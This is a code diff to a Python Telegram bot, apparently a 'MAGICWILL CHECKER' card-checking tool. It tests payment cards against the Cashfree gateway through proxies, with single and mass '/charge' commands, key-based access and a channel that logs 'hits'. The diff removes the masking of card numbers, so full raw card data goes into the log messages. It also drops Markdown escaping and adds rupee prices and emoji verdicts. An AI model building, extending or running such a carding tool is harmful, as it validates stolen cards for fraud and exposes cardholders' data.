@@ -55,16 +55,6 @@ def save_state() -> None:
         json.dump(data, f, indent=2)
 
 
-def escape_md(text: str) -> str:
-    """Escape MarkdownV2 special characters so dynamic text never breaks parsing."""
-    if not text:
-        return text
-    special = r"_*[]()~`>#+-=|{}.!"
-    for ch in special:
-        text = text.replace(ch, "\\" + ch)
-    return text
-
-
 # ==================== HELPERS ====================
 
 def is_authorized(uid: int) -> bool:
@@ -120,21 +110,38 @@ def format_result(card_raw: str, result: Dict, card_bin: Optional[Dict] = None) 
         bank = card_bin.get("bankName", "N/A")
         country = card_bin.get("countryCode", "N/A")
 
+    # Price in INR (₹)
+    price_display = f"₹{amount}" if amount != "N/A" else "₹N/A"
+
     # 3DS ACS link if authentication required
     acs_link = ""
     if txn_status == "AUTHENTICATION_REQUIRED":
-        acs_link = f"\n🔗 3DS Link: {escape_md(str(msg.get('acs_url', 'ACS authentication required')))}"
+        acs_link = f"\n🔗 3DS Link: {msg.get('acs_url', 'ACS authentication required')}"
+
+    verdict_emoji = {
+        "CHARGED": "✅",
+        "DECLINED": "❌",
+        "3D REQUIRED": "⚠️",
+        "CANCELLED": "🚫",
+        "USER_DROPPED": "🚶",
+        "NO RESULT": "❓",
+        "ERROR": "💥",
+        "PENDING": "⏳",
+        "VOID": "⚪",
+        "NOT_ATTEMPTED": "⚪",
+        "FLAGGED": "🚩",
+    }.get(verdict, "❓")
 
     return (
         f"⚡️ 𝐌𝐀𝐆𝐈𝐂𝐖𝐈𝐋𝐋 𝐂𝐇𝐄𝐂𝐊𝐄𝐑 ⚡️\n\n"
-        f"💎 {verdict} 💎\n\n"
-        f"💳 CC : {escape_md(card_raw)}\n"
+        f"{verdict_emoji} {verdict}\n\n"
+        f"💳 CC : {card_raw}\n"
         f"🛒 Gateway : Cashfree\n"
-        f"📝 Response: {escape_md(txn_status)} — {escape_md(txn_message)}\n"
-        f"💵 Price   : ${escape_md(str(amount))}\n\n"
-        f"💳 BIN Info: {escape_md(bin_info)}\n"
-        f"🌐 Bank: {escape_md(bank)}\n"
-        f"🌐 Country: {escape_md(country)}"
+        f"📝 Response: {txn_status} — {txn_message}\n"
+        f"💵 Price   : {price_display}\n\n"
+        f"💳 BIN Info: {bin_info}\n"
+        f"🏦 Bank: {bank}\n"
+        f"🌐 Country: {country}"
         f"{acs_link}\n\n"
         f"━━━━━━━━━━━━━━━━━━━\n"
         f"📬 Made by Riyadh (https://t.me/+s2ZgK-N5I6o5ZDg1)"
@@ -243,12 +250,9 @@ async def send_hit_log(context: ContextTypes.DEFAULT_TYPE, card_raw: str,
         return
     try:
         msg = result.get("response", {}).get("message", {})
-        digits = card_raw.replace("|", "").replace(" ", "")
-        masked = digits[:6] + "*" * max(0, len(digits) - 10) + digits[-4:]
         txn_status = msg.get("txnStatus", "N/A")
         txn_message = msg.get("message", "N/A")
         txn_amount = msg.get("txnAmount", "N/A")
-        txn_id = msg.get("transactionId", "N/A")
 
         bin_info = "N/A"
         bank = "N/A"
@@ -262,21 +266,42 @@ async def send_hit_log(context: ContextTypes.DEFAULT_TYPE, card_raw: str,
 
         verdict = get_verdict_label(txn_status)
 
+        price_display = f"₹{txn_amount}" if txn_amount != "N/A" else "₹N/A"
+
+        verdict_emoji = {
+            "CHARGED": "✅",
+            "DECLINED": "❌",
+            "3D REQUIRED": "⚠️",
+            "CANCELLED": "🚫",
+            "USER_DROPPED": "🚶",
+            "NO RESULT": "❓",
+            "ERROR": "💥",
+            "PENDING": "⏳",
+            "VOID": "⚪",
+            "NOT_ATTEMPTED": "⚪",
+            "FLAGGED": "🚩",
+        }.get(verdict, "❓")
+
+        acs_link = ""
+        if txn_status == "AUTHENTICATION_REQUIRED":
+            acs_link = f"\n🔗 3DS Link: {msg.get('acs_url', 'ACS authentication required')}"
+
         text = (
             f"⚡️ 𝐌𝐀𝐆𝐈𝐂𝐖𝐈𝐋𝐋 𝐂𝐇𝐄𝐂𝐊𝐄𝐑 ⚡️\n\n"
-            f"💎 {verdict} 💎\n\n"
-            f"💳 CC : {escape_md(card_raw)}\n"
+            f"{verdict_emoji} {verdict}\n\n"
+            f"💳 CC : {card_raw}\n"
             f"🛒 Gateway : Cashfree\n"
-            f"📝 Response: {escape_md(txn_status)} — {escape_md(txn_message)}\n"
-            f"💵 Price   : ${escape_md(str(txn_amount))}\n\n"
-            f"💳 BIN Info: {escape_md(bin_info)}\n"
-            f"🌐 Bank: {escape_md(bank)}\n"
-            f"🌐 Country: {escape_md(country)}\n\n"
+            f"📝 Response: {txn_status} — {txn_message}\n"
+            f"💵 Price   : {price_display}\n\n"
+            f"💳 BIN Info: {bin_info}\n"
+            f"🏦 Bank: {bank}\n"
+            f"🌐 Country: {country}"
+            f"{acs_link}\n\n"
             f"━━━━━━━━━━━━━━━━━━━\n"
-            f"📬 User: {escape_md(user_name)} (`{escape_md(str(user_id))}`)\n"
+            f"📬 User: {user_name} ({user_id})\n"
             f"🤖 Made by Riyadh (https://t.me/+s2ZgK-N5I6o5ZDg1)"
         )
-        await context.bot.send_message(chat_id=LOG_CHANNEL, text=text, parse_mode="Markdown")
+        await context.bot.send_message(chat_id=LOG_CHANNEL, text=text)
     except Exception as exc:
         logger.exception("Failed to send hit log to channel: %s", exc)
 
@@ -300,9 +325,8 @@ async def start(update: Update, context: ContextTypes.DEFAULT_TYPE):
         "• `/charge CARD [proxy] [link] [amount]` — single check\n"
         "• `/setproxy http://host:port` — set default proxy\n"
         "• `/mass` — paste multiple cards (one per line) for batch check\n"
-        f"Default link: `{DEFAULT_LINK}`  Amount: `{DEFAULT_AMOUNT}`  "
-        f"Delay: `{CARD_DELAY}s`  Retries: `{MAX_RETRIES}`",
-        parse_mode="Markdown",
+        f"Default link: {DEFAULT_LINK}  Amount: {DEFAULT_AMOUNT}  "
+        f"Delay: {CARD_DELAY}s  Retries: {MAX_RETRIES}"
     )
 
 
@@ -331,7 +355,7 @@ async def charge(update: Update, context: ContextTypes.DEFAULT_TYPE):
     await update.message.reply_text("🔄 Checking card, please wait...")
 
     result, card_bin = await run_with_retries(link, card, amount, proxy)
-    await update.message.reply_text(format_result(args[0], result, card_bin), parse_mode="Markdown")
+    await update.message.reply_text(format_result(args[0], result, card_bin))
 
     # Log hits to channel
     txn_status = result.get("response", {}).get("message", {}).get("txnStatus", "")
@@ -349,10 +373,9 @@ async def setproxy(update: Update, context: ContextTypes.DEFAULT_TYPE):
     if not args:
         current = user_proxies.get(uid)
         await update.message.reply_text(
-            f"Current proxy: `{current or 'none'}`\n"
+            f"Current proxy: {current or 'none'}\n"
             f"Usage: /setproxy http://user:pass@host:port\n"
-            f"Usage: /setproxy clear",
-            parse_mode="Markdown",
+            f"Usage: /setproxy clear"
         )
         return
 
@@ -362,7 +385,7 @@ async def setproxy(update: Update, context: ContextTypes.DEFAULT_TYPE):
         return
 
     user_proxies[uid] = args[0]
-    await update.message.reply_text(f"✅ Proxy set: `{args[0]}`", parse_mode="Markdown")
+    await update.message.reply_text(f"✅ Proxy set: {args[0]}")
 
 
 async def genkey(update: Update, context: ContextTypes.DEFAULT_TYPE):
@@ -375,9 +398,8 @@ async def genkey(update: Update, context: ContextTypes.DEFAULT_TYPE):
     ACTIVE_KEYS[key] = None
     save_state()
     await update.message.reply_text(
-        f"🔑 Key generated: `{key}`\n"
-        f"Tell the user to redeem it with: `/redeem {key}`",
-        parse_mode="Markdown",
+        f"🔑 Key generated: {key}\n"
+        f"Tell the user to redeem it with: /redeem {key}"
     )
 
 
@@ -419,8 +441,7 @@ async def stats(update: Update, context: ContextTypes.DEFAULT_TYPE):
         f"Total authorized users: {total_users}\n"
         f"Total keys: {total_keys}\n"
         f"Used keys: {used_keys}\n"
-        f"Unused keys: {unused_keys}",
-        parse_mode="Markdown",
+        f"Unused keys: {unused_keys}"
     )
 
 
@@ -501,7 +522,7 @@ async def mass(update: Update, context: ContextTypes.DEFAULT_TYPE):
     )
     full_msg = summary + "\n".join(results_text)
     for i in range(0, len(full_msg), 4000):
-        await update.message.reply_text(full_msg[i:i+4000], parse_mode="Markdown")
+        await update.message.reply_text(full_msg[i:i+4000])
 
 
 async def handle_message(update: Update, context: ContextTypes.DEFAULT_TYPE):
